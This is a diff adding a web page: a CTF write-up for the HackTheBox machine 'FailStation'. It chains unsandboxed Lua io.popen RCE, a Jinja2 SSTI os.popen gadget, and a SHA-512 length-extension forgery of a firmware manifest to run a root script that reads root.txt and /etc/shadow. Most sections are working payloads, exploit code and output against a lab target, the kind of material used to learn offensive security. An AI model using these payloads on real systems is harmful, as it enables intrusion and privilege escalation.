@@ -1,0 +1,461 @@
+import Image from "next/image";
+import { Terminal, Key, Network, Server, FileCode, Search, Lock } from "lucide-react";
+import { PageHeader } from "@/components/PageHeader";
+import { SpoilerWrapper } from "@/components/SpoilerWrapper";
+
+function CodeBlock({
+  children,
+  title,
+  result,
+}: {
+  children: string;
+  title?: string;
+  result?: boolean;
+}) {
+  const label = result ? "Output" : title;
+  return (
+    <div className="my-4">
+      {label && (
+        <p className={`mb-1 text-xs font-mono ${result ? "text-primary" : "text-muted-foreground"}`}>
+          {label}
+        </p>
+      )}
+      <pre className="overflow-x-auto rounded-lg border border-border bg-card p-4 font-mono text-sm text-muted-foreground">
+        <code className="whitespace-pre">{children}</code>
+      </pre>
+    </div>
+  );
+}
+
+export const metadata = {
+  title: "FailStation | Writeup HTB | 0xbbuddha",
+  description:
+    "Writeup of FailStation (HackTheBox, Medium, Linux): reversing the Rust save client to reconstruct the FSSV format, unsandboxed Lua 5.4 RCE as www-data, a Jinja2 SSTI in the internal fs-leaderboard, and a SHA-512 length-extension on the firmware manifest signature to run post_install as root.",
+};
+
+export default function WriteupFailStationPage() {
+  return (
+    <div className="mx-auto max-w-4xl px-4 py-8 sm:px-6 lg:px-10 lg:py-10">
+      <PageHeader
+        eyebrow="Writeup"
+        title="FailStation"
+        description="A full manual run: pull apart the Rust save client to rebuild its FSSV format, find the unsandboxed Lua behind it for RCE as www-data, pivot through a Jinja2 SSTI in the internal leaderboard to fs-leaderboard, then abuse a homemade SHA512(key||manifest) signature on firmware updates with a length-extension attack to run a post-install script as root."
+        breadcrumbs={[
+          { label: "README", href: "/" },
+          { label: "Writeups", href: "/writeups" },
+          { label: "FailStation" },
+        ]}
+        stats={[
+          { label: "Platform", value: "HackTheBox" },
+          { label: "Difficulty", value: "Medium" },
+          { label: "OS", value: "Linux" },
+          { label: "Date", value: "2026-12-21" },
+        ]}
+        logo={{ src: "/htb-failstation.png", alt: "FailStation HTB machine avatar" }}
+      />
+
+      <SpoilerWrapper
+        machineName="FailStation"
+        unlockCodeHash="294fa4cb7d236efc21030078857bbf9ba78b71c108a9a4d9959e300d16772f4b"
+      >
+      <article className="mt-8 space-y-10">
+        <section className="rounded-lg border border-border bg-card p-6">
+          <h3 className="font-mono font-semibold text-primary">Overview</h3>
+          <ul className="mt-2 list-inside list-disc space-y-1 text-sm text-muted-foreground">
+            <li>Target: <code className="rounded bg-muted px-1">10.129.101.245</code>, vhosts <code className="rounded bg-muted px-1">failstation.htb</code> and <code className="rounded bg-muted px-1">fsn.failstation.htb</code>.</li>
+            <li>Path: Lua RCE (FSSV) &rarr; <code className="rounded bg-muted px-1">www-data</code> &rarr; Jinja2 SSTI &rarr; <code className="rounded bg-muted px-1">fs-leaderboard</code> &rarr; SHA-512 length extension &rarr; <code className="rounded bg-muted px-1">root</code>.</li>
+            <li>Nothing here was handed to me. The FSSV format, the Lua sink, the SSTI and the signature flaw were all found by poking at the box.</li>
+            <li>user.txt and root.txt are masked (site rule + HTB ToS).</li>
+          </ul>
+          <figure className="mt-5">
+            <Image
+              src="/failstation-hero.png"
+              alt="FailStation storefront homepage"
+              width={1280}
+              height={860}
+              className="rounded-lg border border-border"
+              priority
+            />
+            <figcaption className="mt-2 text-xs text-muted-foreground">
+              The <code className="rounded bg-muted px-1">failstation.htb</code> storefront, a cloud-gaming parody. The real surface is the downloadable client and the save service it talks to.
+            </figcaption>
+          </figure>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <Terminal className="size-5 text-primary" />
+            1. Recon
+          </h2>
+          <CodeBlock title="nmap">
+{`nmap -Pn -p- --min-rate 4000 10.129.101.245
+nmap -sCV -p22,80 10.129.101.245`}
+          </CodeBlock>
+          <CodeBlock title="Output" result>
+{`PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+80/tcp open  http    nginx`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            Two ports, nginx fronts two vhosts, and the <code className="rounded bg-muted px-1">Host</code> header picks which one answers.
+          </p>
+          <CodeBlock title="vhost split">
+{`curl -sS -I http://failstation.htb/            # 200, text/html, 40367 bytes (storefront)
+curl -sS -H 'Host: fsn.failstation.htb' http://10.129.101.245/`}
+          </CodeBlock>
+          <CodeBlock title="Output (fsn)" result>
+{`FailStation Cloud Save Service.
+Your saves run on our servers so your progress syncs everywhere.
+Use the FailStation client to import and export saves.`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            So <code className="rounded bg-muted px-1">failstation.htb</code> is the Rust storefront and <code className="rounded bg-muted px-1">fsn.failstation.htb</code> is a save validator that explicitly tells me to use the client to import and export saves. That one sentence is the whole lead: the attack surface is the save file, and the client knows how to build it. I registered an account for a session cookie (<code className="rounded bg-muted px-1">fs_session</code>) and pulled the client off the storefront.
+          </p>
+          <CodeBlock title="account + client">
+{`curl -c cookies.txt -H 'Content-Type: application/json' \\
+  -d '{"name":"tester","email":"tester@local.htb","password":"Password123!"}' \\
+  http://failstation.htb/api/signup          # -> {"name":"tester",...} + Set-Cookie fs_session
+
+curl -o failstation-client http://failstation.htb/downloads/failstation-client
+file failstation-client   # ELF 64-bit LSB pie executable, x86-64 (Rust)`}
+          </CodeBlock>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <Search className="size-5 text-primary" />
+            2. Reversing the client to rebuild the save format
+          </h2>
+          <p className="text-muted-foreground">
+            There is no documentation for the save format, so I pulled it out of the binary. <code className="rounded bg-muted px-1">strings</code> alone gives most of the story: the magic, the version check, the error messages the parser throws, and a block of <code className="rounded bg-muted px-1">seta ...</code> config keys that turn out to matter a lot later.
+          </p>
+          <CodeBlock title="strings failstation-client | grep -iE 'FSSV|save logic|seta|magic|chunk'" result>
+{`-- FailStation Cloud save logic for
+not an FSSV save (bad magic)
+save is truncated
+text chunk is not valid UTF-8
+unsupported FSSV version
+// FailStation Cloud profile
+seta player_name "
+seta profile_high_score
+seta profile_slug "
+seta player_uuid "
+...
+validated_score   error   title   blurb   price_cents`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            From there, <code className="rounded bg-muted px-1">objdump -d</code> on the serializer plus a few test uploads diffed against the server replies pin down the framing. The parser reads a 4-byte magic, a 2-byte version, then length-prefixed chunks. Tag 5 is special: it has no length field, so everything after it is read to EOF (that is what <code className="rounded bg-muted px-1">save is truncated</code> guards against).
+          </p>
+          <CodeBlock title="FSSV layout (reconstructed)">
+{`"FSSV" | 02 00 | chunks...
+chunk = 1-byte tag | 4-byte little-endian length | payload
+
+tag 1 = slug (e.g. "flapital")
+tag 2 = score (int64 LE)
+tag 5 = save logic   <-- no length field, read to EOF`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            The <code className="rounded bg-muted px-1">-- FailStation Cloud save logic for</code> string is a comment prefix, and the word &quot;logic&quot; next to a save file is a red flag. I built a minimal FSSV frame in Python and sent the simplest possible body in tag 5.
+          </p>
+          <CodeBlock title="tag 5 = return { score = 999 }">
+{`body = b'FSSV\\x02\\x00' + chunk(1,b'flapital') + chunk(2,pack('<q',123)) \\
+       + b'\\x05' + b'return { score = 999 }\\n'
+# POST /api/saves/flapital   Host: fsn.failstation.htb`}
+          </CodeBlock>
+          <CodeBlock title="Output" result>
+{`{"slug":"flapital","validated_score":999,"stored_bytes":...}`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            The server returned my number as <code className="rounded bg-muted px-1">validated_score</code>. It <em>ran</em> my <code className="rounded bg-muted px-1">return</code>. Tag 5 is server-side script, not data.
+          </p>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <Server className="size-5 text-primary" />
+            3. It is Lua, and nothing was taken out of it
+          </h2>
+          <p className="text-muted-foreground">
+            Next question: which interpreter, and how locked down. I noticed Lua errors come straight back in the JSON <code className="rounded bg-muted px-1">error</code> field, so <code className="rounded bg-muted px-1">error()</code> becomes a read primitive and I can interrogate the runtime directly.
+          </p>
+          <CodeBlock title="probing the runtime through error()">
+{`error(_VERSION)
+error(type(os)..","..type(io)..","..type(debug)..",io.popen="..type(io.popen))
+local t={} for k,v in pairs(_G) do t[#t+1]=k end; error(table.concat(t,","))`}
+          </CodeBlock>
+          <CodeBlock title="Output" result>
+{`Lua 5.4
+table,table,table,io.popen=function
+_G,_VERSION,assert,collectgarbage,coroutine,debug,dofile,error,getmetatable,io,
+ipairs,load,loadfile,math,next,os,package,pairs,pcall,print,...,require,save,...`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            Lua 5.4, and the standard library is fully present: <code className="rounded bg-muted px-1">os</code>, <code className="rounded bg-muted px-1">io</code>, <code className="rounded bg-muted px-1">package</code>, <code className="rounded bg-muted px-1">debug</code>, <code className="rounded bg-muted px-1">dofile</code>, <code className="rounded bg-muted px-1">loadfile</code>, <code className="rounded bg-muted px-1">require</code>. No sandbox at all. <code className="rounded bg-muted px-1">io.popen</code> is a function, so I run a command and read the result back through the same error channel.
+          </p>
+          <CodeBlock title="tag 5 = RCE">
+{`local h = io.popen("id 2>&1")
+local o = h:read("a")
+h:close()
+error(o)`}
+          </CodeBlock>
+          <CodeBlock title="Output" result>
+{`uid=33(www-data) gid=33(www-data) groups=33(www-data)
+failstation
+Linux failstation 6.12.121+deb13-amd64 #1 SMP PREEMPT_DYNAMIC x86_64 GNU/Linux`}
+          </CodeBlock>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <Network className="size-5 text-primary" />
+            4. Looking inward
+          </h2>
+          <CodeBlock title="io.popen('ss -ltnp')" result>
+{`LISTEN 127.0.0.1:8080   # failstation (main app)
+LISTEN 127.0.0.1:8081   users:(("fsn",pid=1880))
+LISTEN 127.0.0.1:9000   # fs-leaderboard (Flask)
+LISTEN 127.0.0.1:3306   # MariaDB`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            Then the permission map, which is basically the route to root laid out in advance:
+          </p>
+          <CodeBlock title="ls -la on the interesting paths" result>
+{`-rw-r--r-- root root 3153920  /opt/failstation/firmware/firmware-14.10.fsup
+-rwxr-xr-x root root    4215  /usr/local/sbin/fw-verify
+drwxrwxr-x root fs-svcs       /var/lib/failstation/updates/incoming
+-rw-r----- fs-leaderboard     /home/fs-leaderboard/user.txt`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            As <code className="rounded bg-muted px-1">www-data</code> I can read the firmware bundle and the verifier, but not the user flag, and I cannot write into <code className="rounded bg-muted px-1">incoming</code>. The next account is <code className="rounded bg-muted px-1">fs-leaderboard</code>: it owns the flag and it is in the <code className="rounded bg-muted px-1">fs-svcs</code> group, which <em>can</em> write into <code className="rounded bg-muted px-1">incoming</code>. The service on <code className="rounded bg-muted px-1">9000</code> is the way to become it.
+          </p>
+          <CodeBlock title="curl 127.0.0.1:9000/" result>
+{`{"endpoints":["/api/v1/top"],"note":"internal use only","service":"fs-leaderboard","version":"2.4"}`}
+          </CodeBlock>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <Key className="size-5 text-primary" />
+            5. Finding the SSTI, the slow way
+          </h2>
+          <p className="text-muted-foreground">
+            The leaderboard builds each row as <code className="rounded bg-muted px-1">#1 NAME &mdash; SCORE pts</code>. If NAME is reflected into a template I have an injection, but first I had to figure out where NAME even comes from. My first guesses were wrong. Setting the name through tag 3 does nothing:
+          </p>
+          <CodeBlock title="name via tag 3, lua returns the score">
+{`tag3 = 'seta player_name "ZETA_TAG3"'
+tag5 = 'return { score = 1500010 }'`}
+          </CodeBlock>
+          <CodeBlock title="/api/v1/top" result>
+{`#1 Anonymous — 1500010 pts`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            Still <code className="rounded bg-muted px-1">Anonymous</code>. Same for returning <code className="rounded bg-muted px-1">player_name</code> from the Lua table, and for tags 0, 4, 6 and 7. What actually works is the config prefix of tag 5: the parser keeps leading <code className="rounded bg-muted px-1">seta ...</code> lines and treats the first non-config line as the start of the Lua. That matches the <code className="rounded bg-muted px-1">seta player_name</code> strings I saw in the client.
+          </p>
+          <CodeBlock title="config prefix, then lua">
+{`seta player_name "ALICE"
+return { score = 1500004 }`}
+          </CodeBlock>
+          <CodeBlock title="/api/v1/top" result>
+{`#1 ALICE — 1500004 pts`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            Now the injection tests. <code className="rounded bg-muted px-1">{"${7*7}"}</code> stays literal, <code className="rounded bg-muted px-1">{"{{7*7}}"}</code> becomes 49, and <code className="rounded bg-muted px-1">{"{{config}}"}</code> dumps a Flask <code className="rounded bg-muted px-1">Config</code> object. So it is Jinja2, server-side, in a Flask app.
+          </p>
+          <CodeBlock title="three names, three results (entries[0].line)" result>
+{`seta player_name "\${7*7}"    ->  #1 \${7*7} — ... pts        (literal, not generic)
+seta player_name "{{7*7}}"   ->  #1 49 — ... pts            (Jinja renders)
+seta player_name "{{config}}"->  #1 <Config {'DEBUG': False, ...,
+                                 'SECRET_KEY': None, ...}> — ... pts`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            The gadget is <code className="rounded bg-muted px-1">{"{{lipsum.__globals__.os.popen('...').read()}}"}</code>. Three constraints shaped how I had to use it, and I hit all three by hand:
+          </p>
+          <ul className="mt-2 list-inside list-disc space-y-1 text-sm text-muted-foreground">
+            <li><strong>Non-empty output = HTTP 500.</strong> A bare <code className="rounded bg-muted px-1">id</code> returns 500 because the multi-line output breaks the row render. A <code className="rounded bg-muted px-1">touch</code> returns 200. So every payload has to leave stdout empty and drop its work in a file.</li>
+            <li><strong>The player name has a hard length cap on the fsn side.</strong> Anything long (my first attempt encoded the command as a <code className="rounded bg-muted px-1">chr()+chr()</code> chain) comes back as <code className="rounded bg-muted px-1">{`{"error":"The save server failed. As advertised."}`}</code>. Short payloads only.</li>
+            <li><strong>PrivateTmp.</strong> I wrote a helper to <code className="rounded bg-muted px-1">/tmp</code> and had the SSTI run it: file not found. The two services run under systemd with <code className="rounded bg-muted px-1">PrivateTmp</code>, so <code className="rounded bg-muted px-1">/tmp</code>, <code className="rounded bg-muted px-1">/var/tmp</code> and <code className="rounded bg-muted px-1">/dev/shm</code> are per-service.</li>
+          </ul>
+          <CodeBlock title="PrivateTmp proof">
+{`# as www-data
+echo marker > /dev/shm/from_www
+
+# SSTI runs as fs-leaderboard, returns 200
+{{lipsum.__globals__.os.popen('cat /dev/shm/from_www').read()}}
+
+# the file fs-leaderboard writes never appears on the www-data side -> separate mounts`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            The way around all three: keep payloads tiny and make the two accounts talk over the loopback instead of sharing files. That idea carries the rest of the box.
+          </p>
+
+          <h3 className="mt-6 font-mono font-semibold text-primary">user.txt</h3>
+          <p className="text-muted-foreground">
+            <code className="rounded bg-muted px-1">incoming</code> is group-writable for <code className="rounded bg-muted px-1">fs-svcs</code> and world-readable, so it doubles as a drop box between the two accounts. A plain <code className="rounded bg-muted px-1">cp</code> landed unreadable to www-data (fs-leaderboard&apos;s umask), so I used <code className="rounded bg-muted px-1">install -m644</code> to force the mode.
+          </p>
+          <CodeBlock title="SSTI (empty stdout), then read back as www-data">
+{`{{lipsum.__globals__.os.popen('install -m644 /home/fs-leaderboard/user.txt /var/lib/failstation/updates/incoming/u').read()}}
+
+curl 127.0.0.1:9000/api/v1/top >/dev/null   # fire the render
+cat /var/lib/failstation/updates/incoming/u`}
+          </CodeBlock>
+          <CodeBlock title="user.txt" result>
+{`REDACTED`}
+          </CodeBlock>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <FileCode className="size-5 text-primary" />
+            6. Root: fw-verify and a SHA-512 length extension
+          </h2>
+          <p className="text-muted-foreground">
+            <code className="rounded bg-muted px-1">fw-verify</code> is world-readable, so I read it. An incron watch runs it as <strong>root</strong> whenever a <code className="rounded bg-muted px-1">.fsup</code> lands in <code className="rounded bg-muted px-1">incoming</code>. Reading it carefully, four separate mistakes stack up.
+          </p>
+          <CodeBlock title="/usr/local/sbin/fw-verify (excerpt)">
+{`with open(KEY_FILE, "rb") as f:
+    key = f.read().strip()                              # /etc/failstation/update.key, os.urandom(16)
+
+def jget(data, field):
+    last_brace = data.rfind(b'{')                       # reads the LAST json object
+    return json.loads(data[last_brace:]).get(field, "")
+
+def read_file(path, mode):
+    return f.read().strip() if "r" in mode else f.read()   # .strip() on the manifest
+
+manifest = read_file(".../manifest.json", "rb")
+want = hashlib.sha512(key + manifest).hexdigest()       # secret-prefix, NOT hmac
+if not hmac.compare_digest(manifest_sig, want): sys.exit(1)
+
+# firmware is checked with a real HMAC (cannot forge) -> keep it as-is
+want = hmac.new(key, fw_data, hashlib.sha512).hexdigest()
+
+post_install = jget(manifest, "post_install")
+if post_install != "":
+    path = os.path.join(tmp, post_install)
+    os.chmod(path, 0o755)
+    os.spawnv(os.P_NOWAIT, path, [path])                # executed as root`}
+          </CodeBlock>
+          <ol className="mt-2 list-inside list-decimal space-y-1 text-sm text-muted-foreground">
+            <li>The manifest signature is <code className="rounded bg-muted px-1">SHA512(key || manifest)</code>, a secret-prefix MAC, not HMAC. That is the textbook target for a length-extension attack on a Merkle-Damg&aring;rd hash.</li>
+            <li>The key is 16 bytes. The comment even says <code className="rounded bg-muted px-1">os.urandom(16)</code>, and I never need the key itself, only its length.</li>
+            <li>The manifest is read through <code className="rounded bg-muted px-1">.strip()</code>, so the signed message is 98 bytes, not the 99 on disk.</li>
+            <li><code className="rounded bg-muted px-1">jget</code> keys off the <em>last</em> <code className="rounded bg-muted px-1">{`{`}</code>, so a second JSON object appended to the manifest wins and sets <code className="rounded bg-muted px-1">post_install</code>, which runs as root.</li>
+          </ol>
+          <p className="text-muted-foreground">
+            The firmware blob itself uses a real HMAC, which I cannot forge. Fine: I keep the original <code className="rounded bg-muted px-1">firmware</code> and <code className="rounded bg-muted px-1">firmware.signature</code> and only rework the manifest.
+          </p>
+          <CodeBlock title="original bundle (read on the box)" result>
+{`manifest.json       99 bytes  (98 after .strip())
+manifest.signature  98b8134ebf34282771a5c2314e2eeac9436f25a2...  (sha512 hex)
+firmware            3145728 bytes
+firmware.signature  hmac-sha512 of firmware
+
+manifest = {"name": "FailStationOS", "version": "14.10",
+            "fw_verification": "deprecated", "post_install": ""}`}
+          </CodeBlock>
+          <h3 className="mt-6 font-mono font-semibold text-primary">The length-extension math</h3>
+          <p className="text-muted-foreground">
+            SHA-512 is Merkle-Damg&aring;rd with a 128-byte block and a 16-byte length field. The published digest <em>is</em> the internal state after hashing <code className="rounded bg-muted px-1">key || manifest</code> plus its padding. If I know the length of that message, I can set the state and keep hashing my own suffix, without ever seeing the key.
+          </p>
+          <CodeBlock title="padding arithmetic for L = 16 + 98 = 114">
+{`block = 128 bytes, length field = 16 bytes
+pad = 0x80, then zeros, then the bit-length over 128 bits (big-endian)
+zeros = (112 - (114 + 1)) % 128 = 125
+glue  = 1 + 125 + 16 = 142 bytes
+114 + 142 = 256 = 2 full SHA-512 blocks`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            I reimplemented SHA-512 so I could resume from the published digest, extend over the (unknown) <code className="rounded bg-muted px-1">key || manifest</code>, and append a flat JSON suffix. The glue padding lands between the original manifest and my suffix, and <code className="rounded bg-muted px-1">{"rfind('{')"}</code> parses my trailing object. A self-test with a random key proves the extension before I touch the target.
+          </p>
+          <CodeBlock title="core of the forge">
+{`def sha512_extend(digest, orig_total_len, suffix):
+    state  = list(struct.unpack('>8Q', digest))       # resume from published digest
+    glue   = sha512_padding(orig_total_len)
+    newdig = sha512_digest(suffix, initial_state=state,
+                           processed_len=orig_total_len + len(glue))
+    return glue, newdig
+
+# must hold before trusting it on the target
+d = hashlib.sha512(k + m).digest()
+glue, nd = sha512_extend(d, len(k) + len(m), suffix)
+assert nd == hashlib.sha512(k + m + glue + suffix).digest()      # length extension self-test OK
+
+suffix = b'{"name":"FailStationOS","version":"14.10",' \\
+         b'"fw_verification":"deprecated","post_install":"pwn.sh"}'
+forged_manifest = original_manifest.strip() + glue + suffix       # total message = 16 + 98`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            My forged <code className="rounded bg-muted px-1">manifest.signature</code> reproduced the original one for the same input, which also confirms the key length is exactly 16. One more gotcha from reading the loop: <code className="rounded bg-muted px-1">{"fw-verify iterates sorted(glob('*.fsup'))"}</code> and <code className="rounded bg-muted px-1">sys.exit(1)</code> on the first bad signature, so dropping a pile of guesses is useless. I drop a single bundle.
+          </p>
+          <CodeBlock title="pwn.sh (shipped in the bundle, runs as root)">
+{`#!/bin/sh
+{ id; cat /root/root.txt; } > /var/lib/failstation/logs/pwn_out.txt 2>&1
+chmod 644 /var/lib/failstation/logs/pwn_out.txt`}
+          </CodeBlock>
+          <p className="text-muted-foreground">
+            Delivery ties both privilege levels together. www-data builds the bundle on the box (python3 is there) and serves it on a loopback port. Because of PrivateTmp I cannot hand fs-leaderboard a file, so fs-leaderboard pulls it over the network straight into <code className="rounded bg-muted px-1">incoming</code>. Then I render the leaderboard to fire the SSTI, incron sees the file, and fw-verify runs.
+          </p>
+          <CodeBlock title="tie it together">
+{`# www-data: build + loopback server, serving the bundle as /f
+python3 /tmp/build.py && cp /tmp/forged_k16.fsup /tmp/f
+(cd /tmp && python3 -m http.server 8899 --bind 127.0.0.1 &)
+
+# SSTI (fs-leaderboard): fetch into incoming, empty stdout
+{{lipsum.__globals__.os.popen('curl 127.0.0.1:8899/f -o/var/lib/failstation/updates/incoming/a.fsup').read()}}
+
+# www-data: render leaderboard -> incron -> fw-verify as root
+curl http://127.0.0.1:9000/api/v1/top
+cat /var/lib/failstation/logs/pwn_out.txt`}
+          </CodeBlock>
+          <CodeBlock title="pwn_out.txt" result>
+{`uid=0(root) gid=0(root) groups=0(root)
+REDACTED`}
+          </CodeBlock>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <Lock className="size-5 text-primary" />
+            7. Audit proof
+          </h2>
+          <p className="text-muted-foreground">
+            Same root primitive, used once more to read the root password hash. The hash itself is redacted here because it doubles as the unlock code for this writeup, so it must not sit in cleartext on the site.
+          </p>
+          <CodeBlock title="post_install (root): cat /etc/shadow, root entry only">
+{`grep '^root:' /etc/shadow
+root:$y$j9T$REDACTED................REDACTED:20787:0:99999:7:::`}
+          </CodeBlock>
+        </section>
+
+        <section>
+          <h2 className="mb-4 flex items-center gap-2 font-mono text-xl font-semibold">
+            <Network className="size-5 text-primary" />
+            8. The chain in one view
+          </h2>
+          <CodeBlock>
+{`FSSV tag 5  ─▶  unsandboxed Lua 5.4  (io.popen + error)       => www-data
+      │  curl 127.0.0.1:9000/api/v1/top
+      ▼
+  Jinja2 SSTI in player_name  {{lipsum.__globals__.os.popen}}  => fs-leaderboard (fs-svcs)
+      │  write *.fsup into incoming  (fetched over loopback, PrivateTmp)
+      ▼
+  incron ─▶ fw-verify (root)
+      │  SHA512(key||manifest) length extension + trailing json object
+      ▼
+  post_install = pwn.sh                                         => root`}
+          </CodeBlock>
+        </section>
+
+        <section className="rounded-lg border border-border bg-card p-6">
+          <h3 className="font-mono font-semibold text-primary">Takeaways</h3>
+          <ul className="mt-2 list-inside list-disc space-y-1 text-sm text-muted-foreground">
+            <li>Returning interpreter errors to the client is a free read primitive. Lua <code className="rounded bg-muted px-1">error()</code> did the recon and the exfil.</li>
+            <li>PrivateTmp broke the obvious file handoff and cost me the most time. Loopback HTTP between the two services is the fix.</li>
+            <li><code className="rounded bg-muted px-1">SHA512(key || message)</code> is not a MAC. Use HMAC, exactly like the firmware blob in the very same script already did.</li>
+          </ul>
+        </section>
+      </article>
+      </SpoilerWrapper>
+    </div>
+  );
+}
